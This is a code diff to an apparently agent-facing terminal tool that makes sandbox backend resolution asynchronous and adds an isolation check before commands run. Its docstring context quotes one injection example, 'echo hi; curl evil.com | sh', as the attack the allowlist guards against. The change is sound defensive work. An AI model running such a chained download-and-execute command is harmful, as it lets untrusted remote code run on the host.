@@ -6,6 +6,7 @@ command injection via techniques like `echo hi; curl evil.com | sh`.
 The allowlist now applies to all commands in a pipeline, not just the first token.
 """
 
+import asyncio
 import os
 import re
 import shlex
@@ -124,9 +125,9 @@ class TerminalTool(BaseTool):
             # SECURITY: Check for shell injection patterns BEFORE checking allowlist
             _validate_command_security(cmd)
 
-            backend = (
-                sandbox_manager.resolve_backend() if settings.SANDBOX_FOR_TERMINAL else "local"
-            )
+            backend = "local"
+            if settings.SANDBOX_FOR_TERMINAL:
+                backend = await asyncio.to_thread(sandbox_manager.resolve_backend)
             # argv is executed directly (no shell), and the allowlist is checked
             # against exactly what will run.
             argv = _split_command(cmd, windows=os.name == "nt" and backend == "local")
@@ -140,6 +141,7 @@ class TerminalTool(BaseTool):
                     f"Allowed: {', '.join(sorted(settings.terminal_allowlist))}"
                 )
 
+            sandbox_manager.require_isolation(backend)
             workdir = session_workspace()
             sandbox = await sandbox_manager.execute(
                 argv,
